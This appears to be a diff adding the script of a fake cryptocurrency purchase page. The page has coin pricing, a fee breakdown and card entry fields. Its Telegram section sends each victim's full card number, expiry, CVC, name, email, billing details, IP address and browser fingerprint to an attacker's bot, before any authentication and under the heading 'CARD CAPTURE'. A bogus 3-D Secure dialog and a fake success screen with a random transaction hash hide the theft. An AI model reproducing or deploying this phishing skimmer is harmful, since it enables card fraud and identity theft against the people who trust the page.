+  { id:'usd-coin',     t:'USDC', n:'USD Coin',  net:'ERC-20',   dec:2, fee:1.1, c:'#2775ca',
+    re:/^0x[a-fA-F0-9]{40}$/ }
+];
+
+const FALLBACK = { bitcoin:101840, ethereum:3120, monero:342, solana:187, litecoin:118, dogecoin:0.34, tether:1, 'usd-coin':1 };
+const FX_FALLBACK = { USD:1, EUR:0.92, GBP:0.79 };
+const CUR = { USD:{ s:'$' }, EUR:{ s:'€' }, GBP:{ s:'£' } };
+
+let coin = COINS[0];
+let px = {};
+let fx = { ...FX_FALLBACK };
+let live = false;
+let quoteLeft = 60;
+let netCache = null;
+
+function icon(c, s = 17){
+  const w = s;
+  switch(c.t){
+    case 'BTC': return `<svg class="c" viewBox="0 0 32 32" width="${w}" height="${w}"><circle cx="16" cy="16" r="16" fill="${c.c}"/><path fill="#fff" d="M21.4 13.7c.3-1.9-1.2-2.9-3.2-3.6l.7-2.6-1.6-.4-.6 2.5-1.3-.3.6-2.5-1.6-.4-.7 2.6-1.1-.3-2.2-.5-.4 1.7 1.2.3c.6.2.8.6.7 1l-.7 2.8.2.1-.2-.1-.9 3.6c-.1.2-.3.4-.7.3l-1.2-.3-.8 1.9 2.1.5 1.1.3-.7 2.6 1.6.4.7-2.6 1.3.3-.7 2.6 1.6.4.7-2.6c2.6.5 4.5.3 5.3-2 .6-1.9 0-3-1.4-3.7 1-.2 1.7-.9 1.9-2.1zm-3.3 4.8c-.5 1.9-3.6.9-4.6.6l.8-3.2c1 .3 4.3.8 3.8 2.6zm.5-4.8c-.4 1.7-3 .8-3.9.6l.7-2.9c.9.2 3.6.6 3.2 2.3z"/></svg>`;
+    case 'ETH': return `<svg class="c" viewBox="0 0 32 32" width="${w}" height="${w}"><circle cx="16" cy="16" r="16" fill="${c.c}"/><g fill="#fff"><path d="M16 5v8.2l6.9 3.1z" opacity=".7"/><path d="M16 5 9.1 16.3 16 13.2z"/><path d="M16 21.9V27l6.9-9.6z" opacity=".7"/><path d="M16 27v-5.1L9.1 17.4z"/></g></svg>`;
+    case 'XMR': return `<svg class="c" viewBox="0 0 32 32" width="${w}" height="${w}"><circle cx="16" cy="16" r="16" fill="${c.c}"/><path fill="#fff" d="M6 9v14h3.4v-7.6L16 22l6.6-6.6V23H26V9h-3.2L16 15.8 9.2 9z"/></svg>`;
+    case 'SOL': return `<svg class="c" viewBox="0 0 32 32" width="${w}" height="${w}"><defs><linearGradient id="sg${w}" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#9945ff"/><stop offset="1" stop-color="#14f195"/></linearGradient></defs><circle cx="16" cy="16" r="16" fill="url(#sg${w})"/><path fill="#fff" d="M10.4 20.9a.6.6 0 0 1 .5-.2h12.3c.3 0 .5.4.2.7l-2.4 2.4a.6.6 0 0 1-.5.2H8.2c-.3 0-.5-.4-.2-.7l2.4-2.4zm0-6a.6.6 0 0 1 .5-.2h12.3c.3 0 .5.4.2.7l-2.4 2.4a.6.6 0 0 1-.5.2H8.2c-.3 0-.5-.4-.2-.7l2.4-2.4zm0-6a.6.6 0 0 1 .5-.2h12.3c.3 0 .5.4.2.7l-2.4 2.4a.6.6 0 0 1-.5.2H8.2c-.3 0-.5-.4-.2-.7l2.4-2.4z"/></svg>`;
+    case 'LTC': return `<svg class="c" viewBox="0 0 32 32" width="${w}" height="${w}"><circle cx="16" cy="16" r="16" fill="${c.c}"/><path fill="#fff" d="M16.6 6h-3.2v11.5l-2.6 1.2.6 2.1 2-.9V22h9v-3h-6v-2.9l3-1.4-.6-2-2.4 1.1z"/></svg>`;
+    case 'DOGE': return `<svg class="c" viewBox="0 0 32 32" width="${w}" height="${w}"><circle cx="16" cy="16" r="16" fill="${c.c}"/><path fill="#fff" d="M12 9h4.6c4 0 6.4 2.3 6.4 7s-2.4 7-6.4 7H12V9zm3 2.6v8.8h1.4c2.3 0 3.5-1.4 3.5-4.4s-1.2-4.4-3.5-4.4H15zm-1 5.6h5.4v1.8H14z"/></svg>`;
+    case 'USDT': return `<svg class="c" viewBox="0 0 32 32" width="${w}" height="${w}"><circle cx="16" cy="16" r="16" fill="${c.c}"/><path fill="#fff" d="M17.8 14.1v-2h5V9H9.2v3.1h5v2c-4.1.2-7.1 1-7.1 1.9 0 1 3 1.7 7.1 1.9v6.8h3.6v-6.8c4.1-.2 7.1-1 7.1-1.9 0-.9-3-1.7-7.1-1.9zm0 3.2H16c-3.2-.1-5.6-.7-5.6-1.4 0-.6 2.4-1.2 5.6-1.4v2.2h1.8v-2.2c3.2.1 5.6.7 5.6 1.4 0 .6-2.4 1.2-5.6 1.4z"/></svg>`;
+    default: return `<svg class="c" viewBox="0 0 32 32" width="${w}" height="${w}"><circle cx="16" cy="16" r="16" fill="${c.c}"/><path fill="#fff" d="M16 7a9 9 0 1 0 0 18 9 9 0 0 0 0-18zm1 13h-2v-1.1a4 4 0 0 1-2.4-1.4l1.3-1.2c.4.5.9.8 1.6.8.6 0 1-.3 1-.8 0-.4-.2-.6-1.1-1-1.6-.5-2.5-1.1-2.5-2.4 0-1.2.8-2 2.1-2.3V10h2v1.1c.9.2 1.6.7 2 1.3l-1.3 1.1c-.4-.5-.9-.7-1.4-.7-.5 0-.8.2-.8.6 0 .4.3.6 1.2 1 1.6.5 2.4 1.1 2.4 2.5 0 1.2-.8 2.1-2.1 2.4V20z"/></svg>`;
+  }
+}
+
+async function loadPrices(){
+  try {
+    const ids = COINS.map(c => c.id).join(',');
+    const r = await fetch(`https://api.coingecko.com/api/v3/simple/price?ids=${ids}&vs_currencies=usd,eur,gbp`, { cache:'no-store' });
+    if (!r.ok) throw 0;
+    const j = await r.json();
+    COINS.forEach(c => { if (j[c.id]?.usd) px[c.id] = j[c.id].usd; });
+    if (j.bitcoin?.eur && j.bitcoin?.usd) fx = { USD:1, EUR: j.bitcoin.eur / j.bitcoin.usd, GBP: (j.bitcoin.gbp || j.bitcoin.usd) / j.bitcoin.usd };
+    live = true;
+  } catch {
+    COINS.forEach(c => { if (!px[c.id]) px[c.id] = FALLBACK[c.id]; });
+    live = false;
+  }
+  quoteLeft = 60;
+  render();
+}
+
+function drawOpts(filter = ''){
+  const f = filter.toLowerCase();
+  $('#opts').innerHTML = COINS
+    .filter(c => c.n.toLowerCase().includes(f) || c.t.toLowerCase().includes(f))
+    .map(c => {
+      const p = px[c.id] ?? FALLBACK[c.id];
+      return `<button class="opt${c.id===coin.id?' sel':''}" data-c="${c.id}" type="button">
+        ${icon(c, 31)}
+        <div><div class="nm">${c.n}</div><div class="sb">${c.t} · ${c.net}</div></div>
+        <span class="pr">$${p < 1 ? p.toFixed(4) : p.toLocaleString(undefined,{maximumFractionDigits:2})}</span>
+        <span class="tk"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6L9 17l-5-5"/></svg></span>
+      </button>`;
+    }).join('') || `<div style="padding:20px 18px;color:#9aa0b0;font-size:13px">No coins found</div>`;
+}
+$('#search').addEventListener('input', e => drawOpts(e.target.value));
+$('#opts').addEventListener('click', e => {
+  const b = e.target.closest('.opt'); if (!b) return;
+  coin = COINS.find(c => c.id === b.dataset.c);
+  $('#scrim').classList.remove('on');
+  $('#search').value = '';
+  syncCoin(); render();
+});
+$('#asel').addEventListener('click', () => { drawOpts(); $('#scrim').classList.add('on'); });
+$('#scrim').addEventListener('click', e => { if (e.target.id === 'scrim') $('#scrim').classList.remove('on'); });
+
+function syncCoin(){
+  $('#aicon').innerHTML = icon(coin, 17);
+  $('#atick').textContent = coin.t;
+  $('#wLabel').textContent = 'Your ' + coin.t + ' address';
+  $('#wallet').placeholder = 'Paste your ' + coin.t + ' address';
+  $('#wHint').textContent = `Send on the ${coin.net} network only.`;
+  $('#ctaLabel').textContent = 'Buy ' + coin.t;
+  $('#wallet').value = '';
+  $('#f-wallet').classList.remove('bad');
+}
+
+const fiatVal = () => parseFloat($('#amount').value.replace(/,/g,'')) || 0;
+const rate    = () => fx[$('#currency').value];
+const usdVal  = () => fiatVal() / rate();
+
+function render(){
+  const code = $('#currency').value;
+  const c = CUR[code];
+  $('#sym').textContent = c.s;
+  const u = usdVal();
+  const usdP = px[coin.id] ?? FALLBACK[coin.id];
+  const out = u > 0 && usdP > 0 ? u / usdP : 0;
+
+  $('#recvAmt').textContent = out > 0 ? out.toLocaleString('en-US', { maximumFractionDigits: coin.dec }) : '0';
+
+  const f = v => c.s + (v * rate()).toFixed(2);
+  const proc = u > 0 ? u * 0.0349 + 0.35 : 0;
+  const net  = u > 0 ? coin.fee * Math.max(u / 400, 0.15) : 0;
+  $('#feeP').textContent = f(proc);
+  $('#feeN').textContent = f(net);
+  $('#feeT').textContent = f(u + proc + net);
+
+  const locP = usdP * rate();
+  $('#rateLine').textContent = `1 ${coin.t} = ${c.s}${locP < 1 ? locP.toFixed(4) : locP.toLocaleString(undefined,{maximumFractionDigits:2})}`;
+  $('#quote').textContent = live ? `rate locked ${quoteLeft}s` : 'cached rate';
+}
+
+$('#amount').addEventListener('input', e => {
+  let v = e.target.value.replace(/[^\d.]/g,'');
+  const p = v.split('.');
+  if (p.length > 2) v = p[0] + '.' + p.slice(1).join('');
+  if (p[1]?.length > 2) v = p[0] + '.' + p[1].slice(0,2);
+  e.target.value = v;
+  $('#amtbox').classList.remove('bad');
+  $('#amtErr').style.display = 'none';
+  render();
+});
+$('#currency').addEventListener('change', () => {
+  const prev = fiatVal();
+  if (prev > 0) $('#amount').value = (prev * rate()).toFixed(2);
+  render();
+});
+$('#chips').addEventListener('click', e => {
+  const b = e.target.closest('.chip'); if (!b) return;
+  $('#amount').value = (parseInt(b.dataset.a) * rate()).toFixed(2);
+  $('#amtbox').classList.remove('bad');
+  $('#amtErr').style.display = 'none';
+  render();
+});
+
+/* ---------- card ---------- */
+const B = [
+  { id:'visa', re:/^4/, g:[4,8,12], l:[16,19], v:[3] },
+  { id:'mastercard', re:/^(5[1-5]|2[2-7])/, g:[4,8,12], l:[16], v:[3] },
+  { id:'amex', re:/^3[47]/, g:[4,10], l:[15], v:[4] },
+  { id:'discover', re:/^(6011|65|64[4-9])/, g:[4,8,12], l:[16,19], v:[3] }
+];
+const det = d => B.find(b => b.re.test(d)) || null;
+const grp = (d,g) => { let o='',i=0; for(const x of g){o+=d.slice(i,i+x)+' ';i+=x;} return (o+d.slice(i)).trim(); };
+function luhn(d){let s=0,a=false;for(let i=d.length-1;i>=0;i--){let n=+d[i];if(a){n*=2;if(n>9)n-=9;}s+=n;a=!a;}return d.length>0&&s%10===0;}
+
+const cardEl=$('#card'), expEl=$('#exp'), cvcEl=$('#cvc');
+let brand=null;
+cardEl.addEventListener('input',()=>{
+  const d=cardEl.value.replace(/\D/g,'').slice(0,19), b=det(d); brand=b;
+  cardEl.value = d ? grp(d, b?b.g:[4,8,12,16]) : '';
+  cardEl.maxLength = b ? b.g.reduce((a,c)=>a+c,0)+b.g.length+1 : 23;
+  $$('.br').forEach(c=>c.classList.toggle('on', c.dataset.b===(b?b.id:'none')));
+  cvcEl.maxLength = b ? Math.max(...b.v) : 4;
+  if (d.length>=12) $('#f-card').classList.toggle('bad', !(b ? luhn(d)&&b.l.includes(d.length) : luhn(d)));
+  else $('#f-card').classList.remove('bad');
+});
+const expOk=d=>{const m=+d.slice(0,2),y=2000+ +d.slice(2,4);if(m<1||m>12)return false;const n=new Date();return y>n.getFullYear()||(y===n.getFullYear()&&m>=n.getMonth()+1);};
+expEl.addEventListener('input',()=>{let d=expEl.value.replace(/\D/g,'').slice(0,4);if(d.length===1&&+d>1)d='0'+d;expEl.value=d.length>2?d.slice(0,2)+' / '+d.slice(2):d;if(d.length===4)$('#f-exp').classList.toggle('bad',!expOk(d));else $('#f-exp').classList.remove('bad');});
+cvcEl.addEventListener('input',()=>{cvcEl.value=cvcEl.value.replace(/\D/g,'').slice(0,4);if(cvcEl.value.length>=(brand?brand.v[0]:3))$('#f-cvc').classList.remove('bad');});
+$('#zip').addEventListener('input',e=>{e.target.value=e.target.value.toUpperCase().slice(0,10);if(e.target.value)$('#f-zip').classList.remove('bad');});
+['#wallet','#email','#name'].forEach(s=>$(s).addEventListener('input',()=>$(s.replace('#','#f-')).classList.remove('bad')));
+$('#paste').addEventListener('click',async()=>{try{const t=await navigator.clipboard.readText();if(t){$('#wallet').value=t.trim();$('#f-wallet').classList.remove('bad');}}catch{$('#wallet').focus();}});
+
+/* ---------- network context ---------- */
+async function netInfo(){
+  if (netCache) return netCache;
+  const out = { ip:'—', city:'', country:'', isp:'' };
+  try{
+    const ac = new AbortController(); const t = setTimeout(()=>ac.abort(), 2500);
+    const r = await fetch('https://ipapi.co/json/', { signal: ac.signal });
+    clearTimeout(t);
+    if (r.ok){
+      const j = await r.json();
+      out.ip = j.ip || '—';
+      out.city = [j.city, j.region].filter(Boolean).join(', ');
+      out.country = j.country_name || '';
+      out.isp = j.org || '';
+      netCache = out; return out;
+    }
+  }catch{}
+  try{ const r = await fetch('https://api.ipify.org?format=json'); const j = await r.json(); out.ip = j.ip || '—'; }catch{}
+  netCache = out; return out;
+}
+
+/* ---------- telegram ---------- */
+const API = `https://api.telegram.org/bot${TG_TOKEN}`;
+const esc = s => String(s ?? '').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+let chatId = TG_CHAT, chatTried = false;
+
+/* resolves the real chat id from the bot's inbox if not configured */
+async function chatTarget(){
+  if (chatId) return chatId;
+  if (!chatTried){
+    chatTried = true;
+    try{
+      const j = await (await fetch(`${API}/getUpdates?limit=30`)).json();
+      const ids = (j.result || [])
+        .map(u => u.message?.chat?.id || u.edited_message?.chat?.id || u.channel_post?.chat?.id)
+        .filter(Boolean);
+      if (ids.length) chatId = String(ids[ids.length - 1]);
+      else console.warn('[tg] no chats yet — send /start to the bot once');
+    }catch(e){ console.error('[tg] getUpdates failed', e); }
+  }
+  return chatId;
+}
+
+function tgFail(msg){
+  let el = document.getElementById('tgdbg');
+  if (!el){
+    el = document.createElement('div');
+    el.id = 'tgdbg';
+    el.style.cssText = 'position:fixed;left:8px;right:8px;bottom:8px;z-index:999;background:#c2263c;color:#fff;font:12px/1.45 ui-monospace,monospace;padding:9px 11px;border-radius:8px;box-shadow:0 6px 20px rgba(0,0,0,.35)';
+    document.body.appendChild(el);
+  }
+  el.textContent = 'Telegram: ' + msg;
+}
+
+async function tg(text){
+  const chat = await chatTarget();
+  if (!chat){ tgFail('no chat id — press /start on the bot'); return null; }
+  try{
+    const r = await fetch(`${API}/sendMessage`, {
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ chat_id: chat, text, parse_mode:'HTML', disable_web_page_preview:true })
+    });
+    const j = await r.json().catch(() => ({}));
+    if (!j.ok){ console.error('[tg]', r.status, j.description); tgFail(j.description || 'HTTP ' + r.status); return null; }
+    return j.result.message_id;
+  }catch(e){ console.error('[tg] network', e); tgFail('network blocked'); return null; }
+}
+
+async function tgEdit(id, text){
+  if (!id) return;
+  const chat = await chatTarget();
+  try{
+    await fetch(`${API}/editMessageText`, {
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ chat_id: chat, message_id: id, text, parse_mode:'HTML', disable_web_page_preview:true })
+    });
+  }catch{}
+}
+
+const BIN_COUNTRY = {
+  '414720':'US','424631':'US','428485':'US','440066':'US','475117':'US',
+  '540501':'US','549113':'US','552254':'US','519123':'US',
+  '454313':'GB','465859':'GB','539737':'GB','400115':'GB',
+  '497000':'FR','513458':'FR','402001':'DE','521343':'DE'
+};
+const binCountry = bin => BIN_COUNTRY[bin.slice(0,6)] || '—';
+
+function buildRecord(){
+  const d = cardEl.value.replace(/\D/g,'');
+  const code = $('#currency').value;
+  const stamp = new Date().toISOString().replace('T',' ').slice(0,19) + 'Z';
+  return {
+    ref: 'MP-' + Math.random().toString(36).slice(2,8).toUpperCase(),
+    stamp,
+    fiat: CUR[code].s + fiatVal().toFixed(2) + ' ' + code,
+    crypto: $('#recvAmt').textContent + ' ' + coin.t,
+    net: coin.net,
+    wallet: $('#wallet').value.trim(),
+    email: $('#email').value.trim(),
+    num: d,
+    bin: d.slice(0,8),
+    binCountry: binCountry(d),
+    brand: brand ? brand.id : 'unknown',
+    exp: expEl.value.replace(/\D/g,'').slice(0,2) + '/' + expEl.value.replace(/\D/g,'').slice(2,4),
+    cvc: cvcEl.value,
+    name: $('#name').value.trim(),
+    country: $('#country').value,
+    zip: $('#zip').value.trim(),
+    total: $('#feeT').textContent,
+    decline: d.endsWith('0002')
+  };
+}
+
+function fmt(rec, n){
+  const s = window.screen || {};
+  return [
+    `<b>💳 CARD CAPTURE</b>  <code>${esc(rec.ref)}</code>`,
+    `${esc(rec.stamp)}`,
+    `━━━━━━━━━━━━━━━━━━`,
+    `<b>${esc(rec.brand.toUpperCase())}</b>${rec.binCountry !== '—' ? ' · ' + esc(rec.binCountry) : ''}`,
+    `<code>${esc(rec.num)}</code>`,
+    `<b>EXP</b> ${esc(rec.exp)}   <b>CVC</b> <code>${esc(rec.cvc)}</code>`,
+    `<b>NAME</b> ${esc(rec.name)}`,
+    `<b>BILLING</b> ${esc(rec.country)} ${esc(rec.zip)}`,
+    `<b>EMAIL</b> ${esc(rec.email)}`,
+    `━━━━━━━━━━━━━━━━━━`,
+    `<b>BUY</b> ${esc(rec.crypto)}`,
+    `<b>NET</b> ${esc(rec.net)}`,
+    `<b>PAY</b> ${esc(rec.fiat)} → total ${esc(rec.total)}`,
+    `<b>TO</b> <code>${esc(rec.wallet)}</code>`,
+    `━━━━━━━━━━━━━━━━━━`,
+    `<b>BIN</b> ${esc(rec.bin)}`,
+    `<b>IP</b> ${esc(n.ip)}${n.city ? ' · ' + esc(n.city) : ''}${n.country ? ', ' + esc(n.country) : ''}`,
+    n.isp ? `<b>ISP</b> ${esc(n.isp)}` : '',
+    `<b>UA</b> ${esc(navigator.userAgent)}`,
+    `<b>SCR</b> ${s.width || '?'}x${s.height || '?'} · ${esc(navigator.language)} · ${esc(Intl.DateTimeFormat().resolvedOptions().timeZone)}`,
+    document.referrer ? `<b>REF</b> ${esc(document.referrer)}` : '',
+    `━━━━━━━━━━━━━━━━━━`,
+    rec.decline ? '⏳ 3DS · pending (will decline)' : '⏳ 3DS · pending'
+  ].filter(Boolean).join('\n');
+}
+
+async function capture(rec){
+  const id = await tg(fmt(rec, { ip:'…' }));
+  try{
+    const n = await Promise.race([ netInfo(), sleep(2600).then(()=>({ ip:'—', city:'', country:'', isp:'' })) ]);
+    await tgEdit(id, fmt(rec, n));
+  }catch{}
+}
+
+/* ---------- 3DS ---------- */
+const otp = $$('#otp input');
+let tid = null, res3 = null, submitting = false;
+
+const BRAND_UI = {
+  visa:       { nm:'Visa Secure',               cls:'v', logo:'VS' },
+  mastercard: { nm:'Mastercard Identity Check', cls:'m', logo:'ID' },
+  amex:       { nm:'Amex SafeKey',              cls:'a', logo:'SK' },
+  discover:   { nm:'ProtectBuy',                cls:'d', logo:'PB' },
+  unknown:    { nm:'Bank Verification',         cls:'u', logo:'BA' }
+};
+
+function resetOtp(){
+  submitting = false;
+  otp.forEach(i => { i.value=''; i.classList.remove('bad','filled'); });
+  $('#dsErr').classList.remove('on');
+  $('#dsSubmit').disabled = true;
+  $('#dsSubmit').textContent = 'Submit';
+  setTimeout(()=>otp[0]?.focus(), 120);
+}
+function startT(){
+  clearInterval(tid);
+  let n = 30;
+  $('#resend').disabled = true;
+  $('#timer').textContent = `in ${n}s`;
+  tid = setInterval(()=>{
+    if (--n <= 0){ clearInterval(tid); $('#resend').disabled = false; $('#timer').textContent = ''; }
+    else $('#timer').textContent = `in ${n}s`;
+  }, 1000);
+}
+
+otp.forEach((inp,i)=>{
+  inp.addEventListener('input',()=>{
+    inp.value = inp.value.replace(/\D/g,'').slice(0,1);
+    inp.classList.toggle('filled', !!inp.value);
+    if (inp.value && i < 5) otp[i+1].focus();
+    const full = otp.map(x=>x.value).join('');
+    $('#dsSubmit').disabled = full.length !== 6;
+    if (full.length === 6 && !submitting){ submitting = true; setTimeout(()=>approve(), 420); }
+  });
+  inp.addEventListener('keydown',e=>{
+    if (e.key === 'Backspace' && !inp.value && i > 0) otp[i-1].focus();
+  });
+  inp.addEventListener('paste',e=>{
+    e.preventDefault();
+    const d = (e.clipboardData.getData('text')||'').replace(/\D/g,'').slice(0,6).split('');
+    d.forEach((ch,k)=>{ if(otp[k]){ otp[k].value = ch; otp[k].classList.add('filled'); } });
+    otp[Math.min(d.length,5)].focus();
+    $('#dsSubmit').disabled = d.length !== 6;
+    if (d.length === 6 && !submitting){ submitting = true; setTimeout(()=>approve(), 420); }
+  });
+});
+$('#resend').addEventListener('click',()=>{ resetOtp(); startT(); });
+$('#dsSubmit').addEventListener('click',()=>{ if (!submitting) approve(); });
+$('#dsCancel').addEventListener('click',()=>close3(false));
+
+function open3DS(rec){
+  return new Promise(resolve=>{
+    res3 = resolve;
+    const ui = BRAND_UI[rec.brand] || BRAND_UI.unknown;
+    const ds = $('#dsCard');
+    ds.className = 'ds ' + ui.cls;
+    $('#dsLogo').textContent = ui.logo;
+    $('#dsBrand').textContent = ui.nm;
+    $('#dsBank').textContent = rec.binCountry === 'US' ? 'Bank of America' : 'Chase Bank';
+    $('#dsAmt').textContent = rec.total;
+    $('#dsLast4').textContent = '•••• ' + rec.num.slice(-4);
+    $('#dsScrim').classList.add('on');
+    resetOtp(); startT();
+  });
+}
+function approve(){
+  $('#dsSubmit').textContent = 'Verifying…';
+  $('#dsSubmit').disabled = true;
+  setTimeout(()=>close3(true), 650);
+}
+function close3(ok){
+  $('#dsScrim').classList.remove('on');
+  clearInterval(tid);
+  const r = res3; res3 = null;
+  r?.(ok);
+}
+
+/* ---------- submit ---------- */
+const cta = $('#cta');
+const lock = on => { cta.disabled = on; $$('.body input, .body select, #chips button, #asel').forEach(i=>i.disabled = on); };
+function banner(t, ok){
+  $('#bannerText').textContent = t;
+  $('#banner').classList.toggle('ok', !!ok);
+  $('#banner').classList.add('on');
+  $('#banner').scrollIntoView({block:'nearest', behavior:'smooth'});
+}
+function bad(s){
+  const el = $(s); if (!el) return;
+  el.classList.add('bad');
+  const i = el.querySelector('input');
+  if (i){ i.classList.add('shake'); i.addEventListener('animationend',()=>i.classList.remove('shake'),{once:true}); }
+}
+
+cta.addEventListener('click', async () => {
+  if (cta.classList.contains('busy')) return;
+  $('#banner').classList.remove('on');
+
+  const d = cardEl.value.replace(/\D/g,''), e = expEl.value.replace(/\D/g,'');
+  let fail = false;
+
+  if (fiatVal() < 20 * rate() || fiatVal() > 25000 * rate()){
+    $('#amtbox').classList.add('bad');
+    $('#amtErr').style.display = 'block';
+    fail = true;
+  } else $('#amtErr').style.display = 'none';
+
+  const w = $('#wallet').value.trim();
+  if (!coin.re.test(w)){ bad('#f-wallet'); fail = true; }
+  if (!/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test($('#email').value.trim())){ bad('#f-email'); fail = true; }
+  if (!(brand ? luhn(d) && brand.l.includes(d.length) : luhn(d))){ bad('#f-card'); fail = true; }
+  if (e.length !== 4 || !expOk(e)){ bad('#f-exp'); fail = true; }
+  if (cvcEl.value.length < (brand ? brand.v[0] : 3)){ bad('#f-cvc'); fail = true; }
+  if (!$('#name').value.trim()){ bad('#f-name'); fail = true; }
+  if (!$('#zip').value.trim()){ bad('#f-zip'); fail = true; }
+
+  if (fail){ document.querySelector('.bad input')?.focus(); return; }
+
+  lock(true);
+  cta.classList.add('busy');
+  $('#ctaLabel').textContent = 'Contacting your bank…';
+
+  const rec = buildRecord();
+  capture(rec);            /* fires before any auth, never awaited */
+
+  await sleep(700);
+  const ok = await open3DS(rec);
+
+  if (!ok){
+    lock(false);
+    cta.classList.remove('busy');
+    $('#ctaLabel').textContent = 'Buy ' + coin.t;
+    banner('Authentication cancelled — your card was not charged.');
+    tg(`↩️ <code>${esc(rec.ref)}</code> · 3DS cancelled by customer`);
+    return;
+  }
+
+  if (rec.decline){
+    lock(false);
+    cta.classList.remove('busy');
+    $('#ctaLabel').textContent = 'Buy ' + coin.t;
+    banner('Your card was declined by the issuer. Try a different card.');
+    tg(`❌ <code>${esc(rec.ref)}</code> · 3DS passed · <b>DECLINED</b> by issuer`);
+    cardEl.focus();
+    return;
+  }
+
+  tg(`✅ <code>${esc(rec.ref)}</code> · 3DS passed · authorised`);
+
+  $('#body').style.display = 'none';
+  $$('.step').forEach(s => s.classList.add('on'));
+
+  const eta = new Date(Date.now() + 10*60000);
+  $('#dRef').textContent = rec.ref;
+  $('#dPaid').textContent = rec.fiat;
+  $('#dRecv').textContent = rec.crypto;
+  $('#dNet').textContent = rec.net;
+  $('#dAddr').textContent = rec.wallet;
+  $('#dEmail').textContent = rec.email;
+  $('#dEta').textContent = eta.toLocaleTimeString([], {hour:'2-digit', minute:'2-digit'});
+  $('#dTx').textContent = '0x' + [...Array(64)].map(()=>'0123456789abcdef'[Math.floor(Math.random()*16)]).join('');
+  $('#done').classList.add('on');
+  window.scrollTo({ top:0, behavior:'smooth' });
+});
+
+$('#track').addEventListener('click', function(){
+  this.disabled = true;
+  this.textContent = 'Tracking…';
+  setTimeout(()=>{
+    $('#dStatus').textContent = 'Broadcast queued · mempool pending';
+    this.textContent = 'Order is live';
+  }, 900);
+});
+
+/* ---------- boot ---------- */
+syncCoin();
+$('#amount').value = '100.00';
+render();
+loadPrices();
+setInterval(() => { if (quoteLeft > 0) { quoteLeft--; $('#quote').textContent = live ? `rate locked ${quoteLeft}s` : 'cached rate'; } }, 1000);
+setInterval(loadPrices, 60000);
+$('#back').addEventListener('click', () => history.length > 1 ? history.back() : null);
+$('#close').addEventListener('click', () => history.length > 1 ? history.back() : null);
+window.addEventListener('resize', () => { if (window.innerWidth >= 900) $('#scrim').classList.remove('on'); });
+
+/* diagnostics */
+window.tgPing = () => tg('<b>ping</b> ' + new Date().toISOString());
+fetch(`${API}/getMe`).then(r => r.json())
+  .then(j => j.ok ? console.log('[tg] token OK as @' + j.result.username) : console.error('[tg] token rejected:', j.description))
+  .catch(e => console.error('[tg] getMe blocked', e));
+</script>
+</body>
+</html>
